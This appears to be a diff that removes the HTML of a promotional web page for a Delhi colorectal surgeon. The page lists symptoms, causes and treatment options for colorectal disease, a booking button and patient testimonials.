-						<div class="elementor-element elementor-element-d9def82 elementor-widget elementor-widget-spacer" data-id="d9def82" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-6637486 elementor-widget elementor-widget-heading" data-id="6637486" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">Symptoms of Colorectal Diseases</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-00c3db7 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="00c3db7" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-divider">
-			<span class="elementor-divider-separator">
-						</span>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-60d5c60 elementor-widget elementor-widget-text-editor" data-id="60d5c60" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p class="" data-start="258" data-end="630">Colorectal diseases often manifest through a variety of symptoms, many of which overlap with other digestive conditions. These symptoms can range from mild discomfort to severe pain and bleeding, depending on the underlying issue. Recognizing these signs early can lead to timely intervention, preventing complications such as infection, bowel obstruction, or even cancer.</p><p class="" data-start="632" data-end="832">If you experience any of the following symptoms, it&#8217;s important to consult the best colorectal surgeon in Delhi to evaluate your condition and explore the need for colorectal surgery.</p><p data-start="839" data-end="887"><strong data-start="843" data-end="887">1. Persistent Abdominal Pain or Cramping</strong></p><p class="" data-start="889" data-end="1133">Discomfort or cramping in the lower abdomen may indicate inflammation, infection, or obstruction in the colon or rectum. In diseases like ulcerative colitis, diverticulitis, or colorectal cancer, pain may intensify over time and become chronic.</p><p data-start="1140" data-end="1184"><strong data-start="1144" data-end="1184">2. Blood in Stool or Rectal Bleeding</strong></p><p class="" data-start="1186" data-end="1486">Visible blood in the stool or on toilet paper is a warning sign. While it may result from hemorrhoids or fissures, it can also be an early indication of more serious conditions like colon cancer or inflammatory bowel disease (IBD). Bright red or dark tarry stools warrant immediate medical attention.</p><p data-start="1493" data-end="1536"><strong data-start="1497" data-end="1536">3. Chronic Constipation or Diarrhea</strong></p><p class="" data-start="1538" data-end="1787">Prolonged constipation may suggest blockage or motility issues in the colon, while frequent diarrhea may be associated with IBD or infections. A sudden shift from normal bowel habits to persistent constipation or loose motions should not be ignored.</p><p data-start="1794" data-end="1827"><strong data-start="1798" data-end="1827">4. Change in Bowel Habits</strong></p><p class="" data-start="1829" data-end="2041">This includes alterations in stool frequency, consistency, or shape. Pencil-thin stools, increased urgency, or the feeling of incomplete evacuation can be early signs of colorectal tumors or rectal abnormalities.</p><p data-start="2048" data-end="2093"><strong data-start="2052" data-end="2093">5. Anal Discomfort, Discharge, or Pus</strong></p><p class="" data-start="2095" data-end="2329">Itching, burning, or pus oozing from the anal area could point to infections, fistulae, or abscesses — all of which may require surgical intervention. These symptoms often indicate underlying tissue damage that cannot heal on its own.</p>								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-370f883 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="370f883" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-4046496" data-id="4046496" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-aba1f1b elementor-widget elementor-widget-spacer" data-id="aba1f1b" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-aabfda8 elementor-widget elementor-widget-heading" data-id="aabfda8" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">What causes Colorectal Diseases?</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-d2922ba elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="d2922ba" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-divider">
-			<span class="elementor-divider-separator">
-						</span>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-66ad5e3 elementor-widget elementor-widget-text-editor" data-id="66ad5e3" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p class="" data-start="2506" data-end="2596">A variety of factors can contribute to the development of colorectal disorders, including:</p><ul data-start="2598" data-end="3296"><li class="" data-start="2598" data-end="2664"><p class="" data-start="2600" data-end="2664"><strong data-start="2600" data-end="2609">Aging</strong>: The risk increases significantly after the age of 50.</p></li><li class="" data-start="2665" data-end="2773"><p class="" data-start="2667" data-end="2773"><strong data-start="2667" data-end="2679">Genetics</strong>: A family history of colorectal diseases, especially cancer or polyps, can elevate your risk.</p></li><li class="" data-start="2774" data-end="2880"><p class="" data-start="2776" data-end="2880"><strong data-start="2776" data-end="2799">Sedentary Lifestyle</strong>: Lack of physical activity slows down digestion and increases inflammation risk.</p></li><li class="" data-start="2881" data-end="2953"><p class="" data-start="2883" data-end="2953"><strong data-start="2883" data-end="2894">Obesity</strong>: Increases systemic inflammation and abnormal cell growth.</p></li><li class="" data-start="2954" data-end="3067"><p class="" data-start="2956" data-end="3067"><strong data-start="2956" data-end="2969">Poor Diet</strong>: Diets low in fiber and high in red or processed meats have been linked to colorectal conditions.</p></li><li class="" data-start="3068" data-end="3170"><p class="" data-start="3070" data-end="3170"><strong data-start="3070" data-end="3095">Alcohol &amp; Tobacco Use</strong>: These substances increase the risk of colon polyps and colorectal cancer.</p></li><li class="" data-start="3171" data-end="3296"><p class="" data-start="3173" data-end="3296"><strong data-start="3173" data-end="3199">Inflammatory Disorders</strong>: Chronic inflammation from diseases like IBD can cause long-term damage to the colon and rectum.</p></li></ul>								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-7a76d50 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="7a76d50" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-0f0e53d" data-id="0f0e53d" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-3847ae9 elementor-widget elementor-widget-spacer" data-id="3847ae9" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-4a5bbcf elementor-widget elementor-widget-heading" data-id="4a5bbcf" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">Treatment Options for Colorectal Disease</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-ef420b3 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="ef420b3" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-divider">
-			<span class="elementor-divider-separator">
-						</span>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-75fe43a elementor-widget elementor-widget-text-editor" data-id="75fe43a" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p class="" data-start="288" data-end="692">The treatment of colorectal diseases depends on the type, severity, and stage of the condition. While some cases may be managed with medications and lifestyle changes, others may require surgical intervention. With access to advanced diagnostics and surgical techniques, patients today can expect faster recovery and improved outcomes — especially when guided by the best colorectal surgeon in Delhi.</p><p data-start="288" data-end="692">Let&#8217;s know more about treatment options for Colorectal disease:</p><ul><li class="" data-start="179" data-end="212"><p class="" data-start="181" data-end="212">Lifestyle and dietary changes</p></li><li class="" data-start="213" data-end="272"><p class="" data-start="215" data-end="272">Oral medications (anti-inflammatory, antibiotics, etc.)</p></li><li class="" data-start="273" data-end="324"><p class="" data-start="275" data-end="324">Topical treatments for hemorrhoids and fissures</p></li><li class="" data-start="325" data-end="388"><p class="" data-start="327" data-end="388">Endoscopic procedures (polypectomy, banding, sclerotherapy)</p></li><li class="" data-start="389" data-end="424"><p class="" data-start="391" data-end="424">Laparoscopic colorectal surgery</p></li><li class="" data-start="425" data-end="464"><p class="" data-start="427" data-end="464">Robotic-assisted colorectal surgery</p></li><li class="" data-start="465" data-end="492"><p class="" data-start="467" data-end="492">Open colorectal surgery</p></li><li class="" data-start="493" data-end="513"><p class="" data-start="495" data-end="513">Hemorrhoidectomy</p></li><li class="" data-start="514" data-end="550"><p class="" data-start="516" data-end="550">Fistulotomy and abscess drainage</p></li></ul>								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-ce06937 elementor-section-content-middle elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="ce06937" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-wide">
-					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-e975044" data-id="e975044" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-7aea50b elementor-widget__width-auto elementor-widget-tablet__width-initial elementor-widget elementor-widget-text-editor" data-id="7aea50b" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p><b>Get back to your best with our Top Colorectal Surgeon in Delhi. Schedule an appointment!</b></p>								</div>
-				</div>
-					</div>
-		</div>
-				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-08c2c73" data-id="08c2c73" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-3dd99e9 elementor-align-center elementor-widget elementor-widget-button" data-id="3dd99e9" data-element_type="widget" data-e-type="widget" data-widget_type="button.default">
-				<div class="elementor-widget-container">
-									<div class="elementor-button-wrapper">
-					<a class="elementor-button elementor-button-link elementor-size-sm" href="https://wa.me/919891209609" target="_blank" rel="noopener">
-						<span class="elementor-button-content-wrapper">
-									<span class="elementor-button-text">Book Now</span>
-					</span>
-					</a>
-				</div>
-								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-4cecbe9 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="4cecbe9" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-070a86e" data-id="070a86e" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-18c03ca elementor-widget elementor-widget-spacer" data-id="18c03ca" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-6bd9b29 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="6bd9b29" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-9643597" data-id="9643597" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-f7154a1 elementor-widget elementor-widget-image" data-id="f7154a1" data-element_type="widget" data-e-type="widget" data-widget_type="image.default">
-				<div class="elementor-widget-container">
-															<img decoding="async" src="/wp-content/uploads/elementor/thumbs/cropped-cropped-profile_pic_plal-ra1eto5i00pgvib05o3pl1ou1tqmtj8x7026x6gk2o.jpeg" title="cropped-cropped-profile_pic_plal.jpeg" alt="cropped-cropped-profile_pic_plal.jpeg" class="elementor-animation-bob" loading="lazy" />															</div>
-				</div>
-					</div>
-		</div>
-				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-decd397" data-id="decd397" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-9ff9a96 elementor-widget elementor-widget-spacer" data-id="9ff9a96" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-76e37a6 elementor-widget elementor-widget-heading" data-id="76e37a6" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">Why Dr. Pawanindra Lal is the Best Colorectal Surgeon in Delhi?</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-e8cb680 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="e8cb680" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-divider">
-			<span class="elementor-divider-separator">
-						</span>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-55f8259 elementor-widget elementor-widget-text-editor" data-id="55f8259" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p class="" data-start="68" data-end="511">Dr. Pawanindra Lal is considered the Best Colorectal Surgeon in Delhi due to his extensive experience, exceptional surgical skills, and patient-centric approach. With 35+ years of expertise in treating a wide array of colorectal conditions, including colon cancer, inflammatory bowel diseases, and complex surgeries, Dr. Lal is known for his precision and advanced surgical techniques, which contribute to faster recovery and improved patient outcomes. His personalized care, attention to detail, and commitment to staying at the forefront of medical advancements make him a trusted choice for those seeking high-quality colorectal care. </p>								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-bd551d9 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="bd551d9" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-d7517c6" data-id="d7517c6" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-3b932ca elementor-widget elementor-widget-spacer" data-id="3b932ca" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-605d091 elementor-widget elementor-widget-heading" data-id="605d091" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">Our Happy Patients</h2>				</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-3dae2a3 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="3dae2a3" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-7e38255" data-id="7e38255" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-7308a66 elementor-widget elementor-widget-elementskit-testimonial" data-id="7308a66" data-element_type="widget" data-e-type="widget" data-widget_type="elementskit-testimonial.default">
-				<div class="elementor-widget-container">
-					<div class="ekit-wid-con" ><div class="elementskit-testimonial-slider ekit-testimonia-style-4 arrow_inside " data-config="{&quot;rtl&quot;:false,&quot;arrows&quot;:false,&quot;dots&quot;:false,&quot;pauseOnHover&quot;:true,&quot;autoplay&quot;:true,&quot;speed&quot;:1000,&quot;slidesPerGroup&quot;:1,&quot;slidesPerView&quot;:1,&quot;loop&quot;:false,&quot;spaceBetween&quot;:15,&quot;breakpoints&quot;:{&quot;320&quot;:{&quot;slidesPerView&quot;:1,&quot;slidesPerGroup&quot;:1,&quot;spaceBetween&quot;:10},&quot;768&quot;:{&quot;slidesPerView&quot;:2,&quot;slidesPerGroup&quot;:1,&quot;spaceBetween&quot;:10},&quot;1024&quot;:{&quot;slidesPerView&quot;:1,&quot;slidesPerGroup&quot;:1,&quot;spaceBetween&quot;:15}}}">
-	<div class="ekit-main-swiper swiper">
-		<div class="swiper-wrapper">
-							<div class="swiper-slide">
-					<div class="swiper-slide-inner">
-						<div class="elementskit-single-testimonial-slider elementskit-testimonial-slider-block-style  elementor-repeater-item-78a6de4" >
-							<div class="elementskit-commentor-bio ">
-																	
-																			<div class="elementskit-commentor-image ekit-testimonial--avatar">
-											<img decoding="async" width="2560" height="1707" src="/wp-content/uploads/2025/05/pexels-photo-30324807-30324807-scaled.jpg" class="attachment-full size-full" alt="A confident groom in a stylish blue suit poses indoors, exuding elegance and charm." srcset="/wp-content/uploads/2025/05/pexels-photo-30324807-30324807-scaled.jpg 2560w, /wp-content/uploads/2025/05/pexels-photo-30324807-30324807-300x200.jpg 300w, /wp-content/uploads/2025/05/pexels-photo-30324807-30324807-1024x683.jpg 1024w, /wp-content/uploads/2025/05/pexels-photo-30324807-30324807-768x512.jpg 768w, /wp-content/uploads/2025/05/pexels-photo-30324807-30324807-1536x1024.jpg 1536w, /wp-content/uploads/2025/05/pexels-photo-30324807-30324807-2048x1365.jpg 2048w" sizes="(max-width: 2560px) 100vw, 2560px" />										</div>
-																									<span class="elementskit-profile-info">
-									<strong class="elementskit-author-name">Abhishek Singh</strong>
-									<span class="elementskit-author-des">Patient</span>
-								</span>
-							</div>
-							<div class="elementskit-commentor-content">
-																	
-									<span class="elementskit-watermark-icon ekit_watermark_icon_custom_position">
-										<i aria-hidden="true" class="icon icon-google-review"></i>									</span>
-
-																									<p>I had been suffering from severe abdominal pain and digestive issues for a long time before I consulted Dr. Pawanindra Lal. After a thorough diagnosis, he recommended colorectal surgery. The entire experience, from the consultation to post-surgery care, was exceptional. Dr. Lal's professionalism and expertise as the Best Colorectal Surgeon in Delhi are truly commendable. He explained everything in detail, making me feel comfortable and confident in the treatment plan. Post-surgery recovery was smooth, and I am now pain-free.</p>
-																									<ul class="elementskit-stars">
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																			</ul>
-															</div><!-- .commentor-content END -->
-						</div>
-					</div>
-				</div>
-							<div class="swiper-slide">
-					<div class="swiper-slide-inner">
-						<div class="elementskit-single-testimonial-slider elementskit-testimonial-slider-block-style  elementor-repeater-item-2b21565" >
-							<div class="elementskit-commentor-bio ">
-																	
-																			<div class="elementskit-commentor-image ekit-testimonial--avatar">
-											<img loading="lazy" decoding="async" width="1696" height="2560" src="/wp-content/uploads/2025/05/pexels-photo-2379004-2379004-scaled.jpg" class="attachment-full size-full" alt="Portrait of a happy man with arms crossed, exuding confidence and friendliness." srcset="/wp-content/uploads/2025/05/pexels-photo-2379004-2379004-scaled.jpg 1696w, /wp-content/uploads/2025/05/pexels-photo-2379004-2379004-199x300.jpg 199w, /wp-content/uploads/2025/05/pexels-photo-2379004-2379004-678x1024.jpg 678w, /wp-content/uploads/2025/05/pexels-photo-2379004-2379004-768x1160.jpg 768w, /wp-content/uploads/2025/05/pexels-photo-2379004-2379004-1017x1536.jpg 1017w, /wp-content/uploads/2025/05/pexels-photo-2379004-2379004-1356x2048.jpg 1356w" sizes="(max-width: 1696px) 100vw, 1696px" />										</div>
-																									<span class="elementskit-profile-info">
-									<strong class="elementskit-author-name">Yash Sharma</strong>
-									<span class="elementskit-author-des">Patient</span>
-								</span>
-							</div>
-							<div class="elementskit-commentor-content">
-																	
-									<span class="elementskit-watermark-icon ekit_watermark_icon_custom_position">
-										<i aria-hidden="true" class="icon icon-google-review"></i>									</span>
-
-																									<p>Dr. Pawanindra Lal is hands down the Best Colorectal Surgeon in Delhi. I underwent a complicated colorectal surgery, and his care throughout the process was impeccable. The surgery was successful, and the recovery was faster than I had anticipated. What impressed me the most was his approachable nature and how he made sure I understood the procedure and post-surgery expectations. I am extremely satisfied with my experience and would recommend him to anyone facing similar health challenges.</p>
-																									<ul class="elementskit-stars">
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																			</ul>
-															</div><!-- .commentor-content END -->
-						</div>
-					</div>
-				</div>
-							<div class="swiper-slide">
-					<div class="swiper-slide-inner">
-						<div class="elementskit-single-testimonial-slider elementskit-testimonial-slider-block-style  elementor-repeater-item-195aea9" >
-							<div class="elementskit-commentor-bio ">
-																	
-																			<div class="elementskit-commentor-image ekit-testimonial--avatar">
-											<img loading="lazy" decoding="async" width="1826" height="2560" src="/wp-content/uploads/2025/05/pexels-photo-904117-904117-scaled.jpg" class="attachment-full size-full" alt="A woman in a beautiful blue traditional dress poses elegantly by ivy-covered ruins, exuding grace and charm." srcset="/wp-content/uploads/2025/05/pexels-photo-904117-904117-scaled.jpg 1826w, /wp-content/uploads/2025/05/pexels-photo-904117-904117-214x300.jpg 214w, /wp-content/uploads/2025/05/pexels-photo-904117-904117-730x1024.jpg 730w, /wp-content/uploads/2025/05/pexels-photo-904117-904117-768x1077.jpg 768w, /wp-content/uploads/2025/05/pexels-photo-904117-904117-1096x1536.jpg 1096w, /wp-content/uploads/2025/05/pexels-photo-904117-904117-1461x2048.jpg 1461w" sizes="(max-width: 1826px) 100vw, 1826px" />										</div>
-																									<span class="elementskit-profile-info">
-									<strong class="elementskit-author-name">Tannu Kaushik</strong>
-									<span class="elementskit-author-des">Patient</span>
-								</span>
-							</div>
-							<div class="elementskit-commentor-content">
-																	
-									<span class="elementskit-watermark-icon ekit_watermark_icon_custom_position">
-										<i aria-hidden="true" class="icon icon-google-review"></i>									</span>
-
-																									<p>After several failed treatments for my colon issues, I decided to see Dr. Pawanindra Lal based on recommendations. He truly lives up to his reputation as the Best Colorectal Surgeon in Delhi. His thorough evaluation and surgical approach gave me a new lease on life. My surgery was successful, and the pain I had been enduring for months is now gone. Dr. Lal’s personalized care made all the difference, and I am grateful for his excellent care. I wouldn’t hesitate to recommend him to anyone needing colorectal surgery.</p>
-																									<ul class="elementskit-stars">
